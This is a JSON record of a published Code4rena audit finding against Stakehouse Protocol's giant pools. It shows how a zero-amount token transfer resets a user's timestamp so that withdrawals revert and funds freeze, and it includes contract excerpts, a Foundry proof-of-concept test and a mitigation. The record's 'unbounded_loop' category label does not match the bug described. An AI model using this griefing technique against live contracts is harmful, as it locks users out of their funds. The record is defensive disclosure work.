@@ -1,0 +1,154 @@
+{
+  "assignment": {
+    "category": "dos",
+    "modes": [
+      "content"
+    ],
+    "rule_ids": [
+      "dos.unbounded_loop"
+    ],
+    "subcategory": "unbounded_loop"
+  },
+  "finding": {
+    "auditfirm_id": "2",
+    "auditfirms_auditfirm": {
+      "logo_square": "code4rena_square.png",
+      "name": "Code4rena"
+    },
+    "bookmarked": false,
+    "content": "\n<https://github.com/code-423n4/2022-11-stakehouse/blob/4b6828e9c807f2f7c569e6d721ca1289f7cf7112/contracts/liquid-staking/GiantPoolBase.sol#L69><br>\n<https://github.com/code-423n4/2022-11-stakehouse/blob/4b6828e9c807f2f7c569e6d721ca1289f7cf7112/contracts/liquid-staking/GiantSavETHVaultPool.sol#L66><br>\n<https://github.com/code-423n4/2022-11-stakehouse/blob/4b6828e9c807f2f7c569e6d721ca1289f7cf7112/contracts/liquid-staking/GiantPoolBase.sol#L96>\n\n### Impact\n\nA hacker can prevent users from withdrawing dETH or LPTokens in giant pools.\n\nThis bug causes a revert in:\n\n1.  `WithdrawLP` - `GiantMevAndFeesPool`\n2.  `WithdrawLP` - `GiantSavETHVaultPool`\n3.  `WithdrawDETH` - `GiantSavETHVaultPool`\n\nA hacker can prevent a user from receiving dETH when users are eligible and guaranteed to receive it through their stake.\n\nThis causes a liquidity crunch as the only funds that are possible to withdraw are ETH. There is not enough ETH in the giant pools to facilitate a large withdraw as ETH is staked for LPTokens and dETH.\n\nThe giant pools will become insolvent to returning ETH, dETH or vault LPTokens.\n\n### Proof of Concept\n\nBoth `WithdrawLP` and `WithdrawDETH` act in a similar way:\n\n1.  loop LPtokens received for withdraw\n2.  Check user has enough Giant LP tokens to burn and pool has enough vault LP to give.\n3.  Check that a day has passed since user has interacted with Giant LP Token\n4.  burn tokens\n5.  send tokens\n\nExample of `WithdrawDETH`:<br>\n<https://github.com/code-423n4/2022-11-stakehouse/blob/4b6828e9c807f2f7c569e6d721ca1289f7cf7112/contracts/liquid-staking/GiantSavETHVaultPool.sol#L66>\n\n        function withdrawDETH(\n            address[] calldata _savETHVaults,\n            LPToken[][] calldata _lpTokens,\n            uint256[][] calldata _amounts\n        ) external {\n            uint256 numOfVaults = _savETHVaults.length;\n            require(numOfVaults > 0, \"Empty arrays\");\n            require(numOfVaults == _lpTokens.length, \"Inconsistent arrays\");\n            require(numOfVaults == _amounts.length, \"Inconsistent arrays\");\n\n            // Firstly capture current dETH balance and see how much has been deposited after the loop\n            uint256 dETHReceivedFromAllSavETHVaults = getDETH().balanceOf(address(this));\n            for (uint256 i; i < numOfVaults; ++i) {\n                SavETHVault vault = SavETHVault(_savETHVaults[i]);\n\n                // Simultaneously check the status of LP tokens held by the vault and the giant LP balance of the user\n                for (uint256 j; j < _lpTokens[i].length; ++j) {\n                    LPToken token = _lpTokens[i][j];\n                    uint256 amount = _amounts[i][j];\n\n                    // Check the user has enough giant LP to burn and that the pool has enough savETH vault LP\n                    _assertUserHasEnoughGiantLPToClaimVaultLP(token, amount);\n\n                    require(vault.isDETHReadyForWithdrawal(address(token)), \"dETH is not ready for withdrawal\");\n\n                    // Giant LP is burned 1:1 with LPs from sub-networks\n                    require(lpTokenETH.balanceOf(msg.sender) >= amount, \"User does not own enough LP\");\n\n                    // Burn giant LP from user before sending them dETH\n                    lpTokenETH.burn(msg.sender, amount);\n\n                    emit LPBurnedForDETH(address(token), msg.sender, amount);\n                }\n\n                // Ask\n                vault.burnLPTokens(_lpTokens[i], _amounts[i]);\n            }\n\n            // Calculate how much dETH has been received from burning\n            dETHReceivedFromAllSavETHVaults = getDETH().balanceOf(address(this)) - dETHReceivedFromAllSavETHVaults;\n\n            // Send giant LP holder dETH owed\n            getDETH().transfer(msg.sender, dETHReceivedFromAllSavETHVaults);\n        }\n\nThe bug is in `_assertUserHasEnoughGiantLPToClaimVaultLP` in the last require that checks that a day has passed since the user has interacted with Giant LP Token:<br>\n<https://github.com/code-423n4/2022-11-stakehouse/blob/4b6828e9c807f2f7c569e6d721ca1289f7cf7112/contracts/liquid-staking/GiantPoolBase.sol#L93>\n\n        function _assertUserHasEnoughGiantLPToClaimVaultLP(LPToken _token, uint256 _amount) internal view {\n            require(_amount >= MIN_STAKING_AMOUNT, \"Invalid amount\");\n            require(_token.balanceOf(address(this)) >= _amount, \"Pool does not own specified LP\");\n            require(lpTokenETH.lastInteractedTimestamp(msg.sender) + 1 days < block.timestamp, \"Too new\");\n        }\n\nThe condition `lpTokenETH.lastInteractedTimestamp(msg.sender) + 1 days < block.timestamp` can be set to fail by the hacker. The hacker  transfers 0 `lpTokenETH` tokens to  `msg.sender`. This transfer will update the `lastInteractedTimestamp` to now.\n\nThe above can be done once a day or on-demand by front-running the withdraw commands.\n\n`_afterTokenTransfer` in `GiantLP.sol`:<br>\n<https://github.com/code-423n4/2022-11-stakehouse/blob/4b6828e9c807f2f7c569e6d721ca1289f7cf7112/contracts/liquid-staking/GiantLP.sol#L43>\n\n        function _afterTokenTransfer(address _from, address _to, uint256 _amount) internal override {\n            lastInteractedTimestamp[_from] = block.timestamp;\n            lastInteractedTimestamp[_to] = block.timestamp;\n            if (address(transferHookProcessor) != address(0)) ITransferHookProcessor(transferHookProcessor).afterTokenTransfer(_from, _to, _amount);\n        }\n\n### Foundry POC\n\nThe POC will show how a hacker prevents a user from receiving dETH although they are eligible to receive it.\n\nAdd the following test to `GiantPools.t.sol`:<br>\n<https://github.com/code-423n4/2022-11-stakehouse/blob/4b6828e9c807f2f7c569e6d721ca1289f7cf7112/test/foundry/GiantPools.t.sol#L118>\n\n        function testPreventWithdraw() public {\n            // Set up users and ETH\n            address nodeRunner = accountOne; vm.deal(nodeRunner, 12 ether);\n            address feesAndMevUserOne = accountTwo; vm.deal(feesAndMevUserOne, 4 ether);\n            address savETHUser = accountThree; vm.deal(savETHUser, 24 ether);\n\n            // Register BLS key\n            registerSingleBLSPubKey(nodeRunner, blsPubKeyOne, accountFour);\n\n            // Deposit 24 ETH into giant savETH\n            vm.prank(savETHUser);\n            giantSavETHPool.depositETH{value: 24 ether}(24 ether);\n            assertEq(giantSavETHPool.lpTokenETH().balanceOf(savETHUser), 24 ether);\n            assertEq(address(giantSavETHPool).balance, 24 ether);\n\n            // Deploy 24 ETH from giant LP into savETH pool of LSDN instance\n            bytes[][] memory blsKeysForVaults = new bytes[][](1);\n            blsKeysForVaults[0] = getBytesArrayFromBytes(blsPubKeyOne);\n\n            uint256[][] memory stakeAmountsForVaults = new uint256[][](1);\n            stakeAmountsForVaults[0] = getUint256ArrayFromValues(24 ether);\n\n            giantSavETHPool.batchDepositETHForStaking(\n                getAddressArrayFromValues(address(manager.savETHVault())),\n                getUint256ArrayFromValues(24 ether),\n                blsKeysForVaults,\n                stakeAmountsForVaults\n            );\n            assertEq(address(manager.savETHVault()).balance, 24 ether);\n\n            // Deposit 4 ETH into giant fees and mev\n            vm.startPrank(feesAndMevUserOne);\n            giantFeesAndMevPool.depositETH{value: 4 ether}(4 ether);\n            vm.stopPrank();\n\n            assertEq(address(giantFeesAndMevPool).balance, 4 ether);\n            stakeAmountsForVaults[0] = getUint256ArrayFromValues(4 ether);\n            giantFeesAndMevPool.batchDepositETHForStaking(\n                getAddressArrayFromValues(address(manager.stakingFundsVault())),\n                getUint256ArrayFromValues(4 ether),\n                blsKeysForVaults,\n                stakeAmountsForVaults\n            );\n\n            // Ensure we can stake and mint derivatives\n            stakeAndMintDerivativesSingleKey(blsPubKeyOne);\n\n            IERC20 dETHToken = savETHVault.dETHToken();\n\n            vm.startPrank(accountFive);\n            dETHToken.transfer(address(savETHVault.saveETHRegistry()), 24 ether);\n            vm.stopPrank();\n\n            LPToken[] memory tokens = new LPToken[](1);\n            tokens[0] = savETHVault.lpTokenForKnot(blsPubKeyOne);\n\n            LPToken[][] memory allTokens = new LPToken[][](1);\n            allTokens[0] = tokens;\n\n            stakeAmountsForVaults[0] = getUint256ArrayFromValues(24 ether);\n\n            // User will not have any dETH to start\n            assertEq(dETHToken.balanceOf(savETHUser), 0);\n\n            // Warp ahead -> savETHUser eligible to dETH\n            vm.warp(block.timestamp + 2 days);\n\n            // Send 0 tokens to savETHUser so he cannot withdrawDETH\n            address hacker = address(0xdeadbeef);\n            vm.startPrank(hacker);\n            giantSavETHPool.lpTokenETH().transfer(savETHUser, 0);\n            vm.stopPrank();\n            address[] memory addresses = getAddressArrayFromValues(address(manager.savETHVault()));\n\n            vm.startPrank(savETHUser);\n            // Validate withdrawDETH will revert  \n            vm.expectRevert(\"Too new\");\n            giantSavETHPool.withdrawDETH(addresses, allTokens, stakeAmountsForVaults);\n            vm.stopPrank();    \n        }\n\nTo run the POC execute:\n`yarn test -m \"PreventWithdraw\" -v`\n\nExpected output:\n\n    Running 1 test for test/foundry/GiantPools.t.sol:GiantPoolTests\n    [PASS] testPreventWithdraw() (gas: 3132637)\n    Test result: ok. 1 passed; 0 failed; finished in 9.25ms\n\nTo run with full trace, execute: `yarn test -m \"PreventWithdraw\" -vvvv`\n\n### Tools Used\n\nVS Code, Foundry\n\n### Recommended Mitigation Steps\n\nMake sure transfers in the GiantLP are only for funds larger than (0.001 ETH), this will make the exploitation expensive.\n\n**[vince0656 (Stakehouse) confirmed](https://github.com/code-423n4/2022-11-stakehouse-findings/issues/49#issuecomment-1329524394)**\n\n\n\n***\n\n",
+    "contest_id": "182",
+    "contest_link": "https://code4rena.com/contests/2022-11-lsd-network-stakehouse-contest",
+    "contest_prize_txt": "$90,500 USDC",
+    "finders_count": 12,
+    "firm_logo_square": "code4rena_square.png",
+    "firm_name": "Code4rena",
+    "general_score": 4,
+    "github_link": "https://github.com/code-423n4/2022-11-stakehouse-findings/issues/49",
+    "id": "5909",
+    "impact": "MEDIUM",
+    "issues_issue_finders": [
+      {
+        "wardens_warden": {
+          "handle": "JTJabba"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Trust"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "hihen"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Jeiwan"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "joestakey"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Lambda"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "HE1M"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "0xdeadbeef0x"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "unforgiven"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "V_B"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "minhtrng"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "aphak5010"
+        }
+      }
+    ],
+    "issues_issuetagscore": [
+      {
+        "tags_tag": {
+          "title": "Front-Running"
+        }
+      },
+      {
+        "tags_tag": {
+          "title": "DOS"
+        }
+      }
+    ],
+    "kind": "GIT",
+    "pdf_link": "",
+    "pdf_page_from": 0,
+    "protocol_id": "106",
+    "protocol_name": "Stakehouse Protocol",
+    "protocols_protocol": {
+      "name": "Stakehouse Protocol",
+      "protocols_protocolcategoryscore": [
+        {
+          "protocols_protocolcategory": {
+            "title": "Liquid Staking"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Dexes"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "CDP"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Services"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Cross Chain"
+          },
+          "score": 0.5
+        }
+      ]
+    },
+    "quality_score": 4,
+    "read": false,
+    "report_date": {},
+    "slug": "m-01-freezing-of-funds-hacker-can-prevent-users-withdraws-in-giant-pools-code4rena-stakehouse-protocol-lsd-network-stakehouse-contest-git",
+    "source_link": "https://code4rena.com/reports/2022-11-stakehouse",
+    "sponsor_link": "https://twitter.com/blockswap_team",
+    "sponsor_name": "Stakehouse Protocol",
+    "summary": "\nThis bug report is about a vulnerability in the code-423n4/2022-11-stakehouse repository. The bug causes a revert in the `WithdrawLP` and `WithdrawDETH` functions, which can prevent users from withdrawing dETH or LPTokens in giant pools. This can cause a liquidity crunch as the only funds that are possible to withdraw are ETH, which is not enough to facilitate a large withdraw. The bug is in the `_assertUserHasEnoughGiantLPToClaimVaultLP` function, which checks that a day has passed since the user has interacted with Giant LP Token. A hacker can prevent a user from receiving dETH by transferring 0 `lpTokenETH` tokens to `msg.sender`, which will update the `lastInteractedTimestamp` to now.\n\nThe Proof of Concept (POC) will show how a hacker prevents a user from receiving dETH although they are eligible to receive it. The POC was tested with Foundry, which showed that the `withdrawDETH` function will revert when executed.\n\nTo mitigate this bug, it is recommended to make sure transfers in the GiantLP are only for funds larger than (0.001 ETH), as this will make the exploitation expensive.",
+    "title": "[M-01] Freezing of funds - Hacker can prevent users withdraws in giant pools"
+  }
+}
